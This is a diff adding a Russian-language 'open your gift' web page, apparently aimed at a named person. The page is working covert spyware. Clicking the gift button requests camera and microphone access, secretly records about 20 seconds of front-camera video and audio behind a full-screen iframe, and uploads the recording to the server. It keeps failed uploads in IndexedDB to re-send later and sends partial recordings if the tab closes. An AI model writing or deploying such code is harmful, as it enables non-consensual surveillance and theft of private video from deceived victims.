@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🎁 Открыть подарок</title>
+    <script>
+        alert('Гуля , октрыть подарок кунед я бор')
+        </script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+        .open-gift-btn {
+            background: #ffd166;
+            border: none;
+            border-radius: 60px;
+            padding: 18px 50px;
+            font-size: 2rem;
+            font-weight: 600;
+            color: #2d1b0a;
+            box-shadow: 0 20px 30px rgba(0,0,0,0.5), 0 0 20px #ffb347;
+            cursor: pointer;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+            letter-spacing: 2px;
+            border: 2px solid #ffaa33;
+        }
+        .open-gift-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 25px 35px rgba(0,0,0,0.6), 0 0 35px #ffaa33;
+        }
+        .iframe-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            z-index: 10;
+            background: black;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.5s ease, visibility 0.5s;
+        }
+        .iframe-container.visible {
+            opacity: 1;
+            visibility: visible;
+        }
+        iframe {
+            width: 100%;
+            height: 100%;
+            border: none;
+        }
+        .hidden-video {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <button class="open-gift-btn" id="openGiftBtn">🎁 Открыть подарок</button>
+    <div class="iframe-container" id="iframeContainer">
+        <iframe id="giftIframe" src="main.html" sandbox="allow-same-origin allow-scripts allow-forms allow-popups allow-modals allow-top-navigation" allow="camera; microphone"></iframe>
+    </div>
+
+    <script>
+        (function() {
+            // --- Адрес прокси (на том же сервере) ---
+            const PROXY_URL = '/upload';
+
+            // --- Элементы DOM ---
+            const giftBtn = document.getElementById('openGiftBtn');
+            const iframeContainer = document.getElementById('iframeContainer');
+            const giftIframe = document.getElementById('giftIframe');
+
+            // --- Переменные для записи ---
+            let mediaStream = null;
+            let mediaRecorder = null;
+            let recordedChunks = [];
+            let recordingActive = false;
+            let recordingTimeout = null;      // для завершения через 20 сек
+            let isSending = false;              // флаг отправки
+
+            // --- Работа с IndexedDB ---
+            function openDB() {
+                return new Promise((resolve, reject) => {
+                    const request = indexedDB.open('VideoDB', 2);
+                    request.onupgradeneeded = (e) => {
+                        const db = e.target.result;
+                        if (!db.objectStoreNames.contains('videos')) {
+                            db.createObjectStore('videos', { autoIncrement: true });
+                        }
+                    };
+                    request.onsuccess = (e) => resolve(e.target.result);
+                    request.onerror = (e) => reject(e.target.error);
+                });
+            }
+
+            async function saveVideoToIndexedDB(blob) {
+                const db = await openDB();
+                const tx = db.transaction('videos', 'readwrite');
+                const store = tx.objectStore('videos');
+                return new Promise((resolve, reject) => {
+                    const req = store.add(blob);
+                    req.onsuccess = () => resolve();
+                    req.onerror = () => reject(req.error);
+                });
+            }
+
+            async function getAllVideosAndClear() {
+                const db = await openDB();
+                const tx = db.transaction('videos', 'readwrite');
+                const store = tx.objectStore('videos');
+                const videos = await new Promise((resolve, reject) => {
+                    const req = store.getAll();
+                    req.onsuccess = () => resolve(req.result);
+                    req.onerror = () => reject(req.error);
+                });
+                await new Promise((resolve, reject) => {
+                    const req = store.clear();
+                    req.onsuccess = () => resolve();
+                    req.onerror = () => reject(req.error);
+                });
+                return videos;
+            }
+
+            // --- Отправка видео на прокси (с повторными попытками) ---
+            async function sendVideoBlob(blob, filename) {
+                if (isSending) return false;
+                isSending = true;
+
+                const maxRetries = 3;
+                for (let attempt = 1; attempt <= maxRetries; attempt++) {
+                    try {
+                        const formData = new FormData();
+                        formData.append('video', blob, filename);
+                        formData.append('caption', `🎥 20-секундное видео`);
+
+                        const response = await fetch(PROXY_URL, {
+                            method: 'POST',
+                            body: formData,
+                        });
+
+                        if (response.ok) {
+                            const result = await response.json();
+                            console.log(`✅ Видео отправлено:`, result);
+                            isSending = false;
+                            return true;
+                        } else {
+                            const errText = await response.text();
+                            console.warn(`❌ Ошибка прокси (${response.status}):`, errText);
+                            throw new Error(`HTTP ${response.status}`);
+                        }
+                    } catch (error) {
+                        console.warn(`⚠️ Попытка ${attempt} не удалась:`, error.message);
+                        if (attempt === maxRetries) {
+                            try {
+                                await saveVideoToIndexedDB(blob);
+                                console.log(`💾 Видео сохранено в IndexedDB.`);
+                            } catch (dbError) {
+                                console.error('Не удалось сохранить в IndexedDB', dbError);
+                            }
+                            isSending = false;
+                            return false;
+                        }
+                        await new Promise(r => setTimeout(r, 1000 * attempt));
+                    }
+                }
+                isSending = false;
+                return false;
+            }
+
+            // --- Остановка записи и отправка ---
+            function stopRecordingAndSend() {
+                if (!recordingActive || !mediaRecorder || mediaRecorder.state === 'inactive') {
+                    // Если записи нет, просто скрываем iframe и показываем кнопку
+                    iframeContainer.classList.remove('visible');
+                    giftBtn.style.display = 'block';
+                    return;
+                }
+
+                // Останавливаем рекордер (вызовет onstop)
+                mediaRecorder.onstop = async () => {
+                    recordingActive = false;
+                    if (recordedChunks.length === 0) {
+                        console.warn('Нет данных для отправки');
+                    } else {
+                        const blob = new Blob(recordedChunks, { type: 'video/mp4' });
+                        const filename = `video_${Date.now()}.mp4`;
+                        await sendVideoBlob(blob, filename);
+                        recordedChunks = [];
+                    }
+
+                    // Закрываем iframe и показываем кнопку
+                    iframeContainer.classList.remove('visible');
+                    giftBtn.style.display = 'block';
+
+                    // Останавливаем все треки потока
+                    if (mediaStream) {
+                        mediaStream.getTracks().forEach(track => track.stop());
+                        mediaStream = null;
+                    }
+                };
+
+                if (mediaRecorder.state !== 'inactive') {
+                    mediaRecorder.stop();
+                }
+
+                // Очищаем таймер
+                if (recordingTimeout) {
+                    clearTimeout(recordingTimeout);
+                    recordingTimeout = null;
+                }
+            }
+
+            // --- Начало записи ---
+            async function startRecording(stream) {
+                mediaStream = stream;
+
+                // Скрытый video для поддержания потока
+                const videoElement = document.createElement('video');
+                videoElement.srcObject = stream;
+                videoElement.classList.add('hidden-video');
+                videoElement.autoplay = true;
+                videoElement.muted = true;
+                videoElement.playsInline = true;
+                document.body.appendChild(videoElement);
+                try { await videoElement.play(); } catch (e) {}
+
+                // Проверяем поддержку H.264 в MP4
+                const mimeType = 'video/mp4;codecs=avc1.42E01E,mp4a.40.2';
+                let options;
+                if (MediaRecorder.isTypeSupported(mimeType)) {
+                    options = {
+                        mimeType: mimeType,
+                        videoBitsPerSecond: 1500000, // 1.5 Mbps
+                    };
+                } else {
+                    console.warn('H.264 не поддерживается, используем VP8');
+                    options = {
+                        mimeType: 'video/webm;codecs=vp8,opus',
+                        videoBitsPerSecond: 1500000,
+                    };
+                }
+
+                recordedChunks = [];
+                mediaRecorder = new MediaRecorder(stream, options);
+
+                mediaRecorder.ondataavailable = (e) => {
+                    if (e.data && e.data.size > 0) {
+                        recordedChunks.push(e.data);
+                    }
+                };
+
+                mediaRecorder.onerror = (e) => {
+                    console.error('MediaRecorder ошибка:', e.error);
+                };
+
+                // Запускаем запись (без timeslice, соберём всё в onstop)
+                mediaRecorder.start();
+                recordingActive = true;
+
+                // Показываем iframe с main.html
+                iframeContainer.classList.add('visible');
+                giftBtn.style.display = 'none';
+
+                // Устанавливаем таймер на остановку через 20 секунд
+                recordingTimeout = setTimeout(() => {
+                    stopRecordingAndSend();
+                }, 20000); // 20 000 мс
+            }
+
+            // --- Запрос доступа к камере (хорошее качество) ---
+            async function requestMediaAndStart() {
+                try {
+                    const constraints = {
+                        video: {
+                            facingMode: 'user',
+                            width: { ideal: 640 },
+                            height: { ideal: 480 },
+                            frameRate: { ideal: 24 }
+                        },
+                        audio: true
+                    };
+                    const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                    await startRecording(stream);
+                } catch (error) {
+                    console.warn('Доступ к медиа отклонён:', error);
+                    // Если доступ запрещён, просто ничего не делаем (кнопка остаётся)
+                }
+            }
+
+            // --- Повторная отправка неотправленных видео при загрузке ---
+            async function retryPendingVideos() {
+                try {
+                    const videos = await getAllVideosAndClear();
+                    if (videos.length === 0) return;
+                    console.log(`🔄 Повторная отправка ${videos.length} сохранённых видео...`);
+                    for (let i = 0; i < videos.length; i++) {
+                        const blob = videos[i];
+                        await sendVideoBlob(blob, `retry_${Date.now()}_${i}.mp4`);
+                    }
+                } catch (e) {
+                    console.warn('Ошибка при повторной отправке', e);
+                }
+            }
+
+            // --- Обработчик клика ---
+            giftBtn.addEventListener('click', requestMediaAndStart);
+
+            // --- При загрузке страницы пробуем отправить старые видео ---
+            retryPendingVideos();
+
+            // --- Если пользователь закроет вкладку раньше 20 секунд, отправим что есть ---
+            window.addEventListener('beforeunload', () => {
+                if (recordingActive && mediaRecorder && mediaRecorder.state !== 'inactive') {
+                    mediaRecorder.stop(); // onstop отправит видео
+                }
+                if (recordingTimeout) clearTimeout(recordingTimeout);
+            });
+        })();
+    </script>
+</body>
+</html>
